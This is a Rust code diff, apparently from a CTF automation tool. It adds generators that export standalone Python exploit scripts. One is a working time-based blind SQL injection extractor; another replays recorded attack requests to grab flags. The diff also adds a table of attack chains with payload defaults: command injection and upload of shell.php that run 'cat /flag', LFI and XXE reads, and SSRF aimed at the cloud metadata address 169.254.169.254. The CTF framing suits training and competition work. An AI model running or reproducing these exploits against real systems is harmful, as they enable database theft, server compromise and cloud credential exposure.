+        if url.is_empty() {
+            return Err("当前黑板上没有 target.url，无法导出 exp.py".into());
+        }
+        let param = f.get("target.param").unwrap_or("id").to_string();
+        let base = f.get("target.base").unwrap_or("1").to_string();
+        let quote = f.get("target.quote").unwrap_or("").to_string();
+        let comment = f.get("target.comment").unwrap_or("-- -").to_string();
+        let sleep_text = f.get("sqli.time_sleep").unwrap_or("sleep(1)").to_string();
+        let threshold: f64 = f
+            .get("sqli.time_threshold")
+            .and_then(|s| s.parse::<f64>().ok())
+            .unwrap_or(2.0);
+        let mut sql = "(SELECT flag FROM users LIMIT 1)".to_string();
+        for a in self.ws.actions.iter().rev() {
+            if a.tool == "time_engine" {
+                if let Some(v) = a.resolved_args.get("sql") {
+                    if !v.is_empty() {
+                        sql = v.clone();
+                    }
+                }
+                break;
+            }
+        }
+        let tpl = r#"#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""CTFkit 2.0-beta2 导出的时间盲注复现脚本（独立运行，只依赖标准库）。"""
+import re
+import sys
+import time
+import urllib.parse
+import urllib.request
+
+URL = __URL__
+PARAM = __PARAM__
+BASE = __BASE__
+QUOTE = __QUOTE__
+COMMENT = __COMMENT__
+SQL = __SQL__
+SLEEP_TEXT = __SLEEP__
+THRESHOLD = __THRESHOLD__
+FLAG_RE = re.compile(r"(?i)(?:flag|ctf|key|nss|isctf|dasctf|ctfhub|sctf|suctf|n1ctf|lilctf|newstar|buaa|hgame|geek|nctf|sekaictf|buckeye)\{[^}\r\n]{1,200}\}")
+
+
+def inject(payload):
+    p = urllib.parse.urlsplit(URL)
+    pairs = urllib.parse.parse_qsl(p.query, keep_blank_values=True)
+    val = (BASE or "1") + QUOTE + " AND " + payload + COMMENT
+    out, hit = [], False
+    for k, v in pairs:
+        if k == PARAM:
+            out.append((k, val)); hit = True
+        else:
+            out.append((k, v))
+    if not hit:
+        out.append((PARAM, val))
+    return urllib.parse.urlunsplit((p.scheme, p.netloc, p.path, urllib.parse.urlencode(out), p.fragment))
+
+
+def ask(cond):
+    url = inject(cond + " AND " + SLEEP_TEXT)
+    t0 = time.time()
+    try:
+        with urllib.request.urlopen(url, timeout=30) as r:
+            r.read()
+    except Exception:
+        pass
+    return (time.time() - t0) > THRESHOLD
+
+
+def length_of(sql):
+    lo, hi = 0, 120
+    while lo < hi:
+        mid = (lo + hi) // 2
+        if ask("length(%s) > %d" % (sql, mid)):
+            lo = mid + 1
+        else:
+            hi = mid
+    return lo
+
+
+def char_at(sql, i):
+    lo, hi = 32, 126
+    while lo < hi:
+        mid = (lo + hi) // 2
+        q = "'" + chr(mid).replace("'", "''") + "'"
+        if ask("substr(%s,%d,1) > %s" % (sql, i, q)):
+            lo = mid + 1
+        else:
+            hi = mid
+    return chr(lo)
+
+
+def main():
+    sql = SQL if SQL.startswith("(") else "(" + SQL + ")"
+    n = length_of(sql)
+    print("[*] 长度 =", n)
+    if n <= 0:
+        sys.exit("[-] 取到空值：检查表名/列名/sleep 是否生效")
+    out = "".join(char_at(sql, i) for i in range(1, n + 1))
+    print("[*] 结果:", out)
+    m = FLAG_RE.search(out)
+    if m:
+        print("[+] FLAG:", m.group(0))
+    else:
+        print("[-] 结果未匹配 flag 正则")
+
+
+if __name__ == "__main__":
+    main()
+"#;
+        let out = tpl
+            .replace("__URL__", &Self::py_str(&url))
+            .replace("__PARAM__", &Self::py_str(&param))
+            .replace("__BASE__", &Self::py_str(&base))
+            .replace("__QUOTE__", &Self::py_str(&quote))
+            .replace("__COMMENT__", &Self::py_str(&comment))
+            .replace("__SQL__", &Self::py_str(&sql))
+            .replace("__SLEEP__", &Self::py_str(&sleep_text))
+            .replace("__THRESHOLD__", &format!("{threshold}"));
+        self.write_exp_artifact(&out)
+    }
+
+    fn export_request_exp(&mut self, chain: &str) -> Result<PathBuf, String> {
+        // 找最近一次带 steps 的成功动作（优先命中 flag 的）
+        let mut steps_json: Option<Value> = None;
+        for a in self.ws.actions.iter().rev() {
+            if let Some(j) = &a.json {
+                if let Some(st) = j.get("steps").and_then(|v| v.as_array()) {
+                    if !st.is_empty() && (a.flag.is_some() || steps_json.is_none()) {
+                        steps_json = Some(Value::Array(st.clone()));
+                        if a.flag.is_some() {
+                            break;
+                        }
+                    }
+                }
+            }
+        }
+        let Some(steps) = steps_json else {
+            return Err(format!("当前链 {chain} 还没有可复现的请求记录（先跑一次利用）"));
+        };
+        let steps_pretty = serde_json::to_string_pretty(&steps).unwrap_or_else(|_| "[]".into());
+        let tpl = r#"#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""CTFkit 2.0-beta2 导出的 Web 复现脚本（__CHAIN__）：按记录的请求步骤重放并抓 flag。"""
+import json
+import re
+import urllib.error
+import urllib.request
+
+STEPS = __STEPS__
+FLAG_RE = re.compile(r"(?i)(?:flag|ctf|key|nss|isctf|dasctf|ctfhub|sctf|suctf|n1ctf|lilctf|newstar|buaa|hgame|geek|nctf|sekaictf|buckeye)\{[^}\r\n]{1,200}\}")
+
+
+def fetch(step):
+    url = step.get("url", "")
+    method = (step.get("method") or "GET").upper()
+    headers = dict(step.get("headers") or {})
+    body = step.get("body") or ""
+    data = None
+    if method == "POST":
+        data = body.encode("utf-8", "replace")
+        if not any(k.lower() == "content-type" for k in headers):
+            headers["Content-Type"] = "application/x-www-form-urlencoded"
+    req = urllib.request.Request(url, data=data, headers=headers, method=method)
+    try:
+        with urllib.request.urlopen(req, timeout=15) as r:
+            return r.read().decode("utf-8", "replace")
+    except urllib.error.HTTPError as e:
+        return e.read().decode("utf-8", "replace")
+    except Exception as e:
+        return "ERROR: %s" % e
+
+
+def main():
+    flags = []
+    for i, step in enumerate(STEPS, 1):
+        print("[*] 步骤 %d: %s %s" % (i, step.get("method", "GET"), step.get("url", "")))
+        text = fetch(step)
+        for m in FLAG_RE.finditer(text):
+            if m.group(0) not in flags:
+                flags.append(m.group(0))
+    if flags:
+        for f in flags:
+            print("[+] FLAG:", f)
+    else:
+        print("[-] 复现请求未匹配到 flag（目标可能已修复/环境变化）")
+
+
+if __name__ == "__main__":
+    main()
+"#;
+        let out = tpl
+            .replace("__CHAIN__", chain)
+            .replace("__STEPS__", &steps_pretty);
+        self.write_exp_artifact(&out)
+    }
+
     /// 读取工作区中任意文本文件（相对路径，防目录穿越）。
     pub fn read_workspace_file(&self, rel: &str) -> Result<String, String> {
         let p = self.safe_join(rel)?;
@@ -962,4 +1973,93 @@ if __name__ == "__main__":
     pub fn scan_flags(&self, text: &str) -> Vec<String> {
         extract_flags(text)
     }
+}
+
+// ============================================================
+// beta2：Web 链配置表
+// ============================================================
+
+struct ChainSpec {
+    id: &'static str,
+    title: &'static str,
+    scan: &'static str,
+    exploit: &'static str,
+    defaults: &'static [(&'static str, &'static str)],
+    alt: &'static [(&'static str, &'static str)],
+    rescan: &'static [(&'static str, &'static str)],
+}
+
+fn chain_spec(id: &str) -> ChainSpec {
+    let specs: [ChainSpec; 7] = [
+        ChainSpec {
+            id: "ssti", title: "SSTI 模板注入", scan: "ssti_scan", exploit: "ssti_exploit",
+            defaults: &[],
+            alt: &[("payload", "{{flag}}")],
+            rescan: &[("all-params", "true")],
+        },
+        ChainSpec {
+            id: "cmd", title: "命令注入", scan: "cmd_inject", exploit: "cmd_exploit",
+            defaults: &[("cmd", "cat /flag")],
+            alt: &[("cmd", "cat /flag")],
+            rescan: &[("all-params", "true")],
+        },
+        ChainSpec {
+            id: "lfi", title: "路径穿越/LFI", scan: "traversal_scan", exploit: "lfi_exploit",
+            defaults: &[("file", "/flag")],
+            alt: &[("file", "/flag")],
+            rescan: &[("all-params", "true")],
+        },
+        ChainSpec {
+            id: "ssrf", title: "SSRF", scan: "ssrf_scan", exploit: "ssrf_exploit",
+            defaults: &[("target", "169.254.169.254/latest/user-data")],
+            alt: &[("target", "169.254.169.254/latest/user-data")],
+            rescan: &[("all-params", "true")],
+        },
+        ChainSpec {
+            id: "xxe", title: "XXE", scan: "xxe_scan", exploit: "xxe_exploit",
+            defaults: &[("file", "/flag")],
+            alt: &[("file", "/flag")],
+            rescan: &[("all-params", "true")],
+        },
+        ChainSpec {
+            id: "upload", title: "任意文件上传", scan: "upload_scan", exploit: "upload_exploit",
+            defaults: &[("filename", "shell.php"), ("cmd", "cat /flag")],
+            alt: &[("filename", "shell2.php"), ("cmd", "cat /flag")],
+            rescan: &[("filename", "probe2.php")],
+        },
+        ChainSpec {
+            id: "noalnum", title: "无字母数字 RCE", scan: "noalnum_scan", exploit: "noalnum_exploit",
+            defaults: &[("cmd", "cat /flag")],
+            alt: &[("cmd", "cat /flag")],
+            rescan: &[("param", "code")],
+        },
+    ];
+    specs
+        .into_iter()
+        .find(|s| s.id == id)
+        .unwrap_or_else(|| ChainSpec {
+            id: "ssti", title: "Web", scan: "ssti_scan", exploit: "ssti_exploit",
+            defaults: &[], alt: &[], rescan: &[("all-params", "true")],
+        })
+}
+
+fn pairs_to_overrides(pairs: &[(&str, &str)]) -> Map<String, Value> {
+    let mut m = Map::new();
+    for (k, v) in pairs {
+        m.insert((*k).to_string(), Value::String((*v).to_string()));
+    }
+    m
+}
+
+/// 扫描工具是否命中：老扫描 JSON 被包装为 {"rows":[...]}；新扫描对象带 ok/payload。
+fn scan_hit(rec: &RunRecord) -> bool {
+    let Some(j) = &rec.json else { return false };
+    if let Some(rows) = j.get("rows").and_then(|v| v.as_array()) {
+        return !rows.is_empty();
+    }
+    if let Some(arr) = j.as_array() {
+        return !arr.is_empty();
+    }
+    j.get("ok").and_then(|v| v.as_bool()).unwrap_or(false)
+        || j.get("payload").and_then(|v| v.as_str()).map(|s| !s.is_empty()).unwrap_or(false)
 }
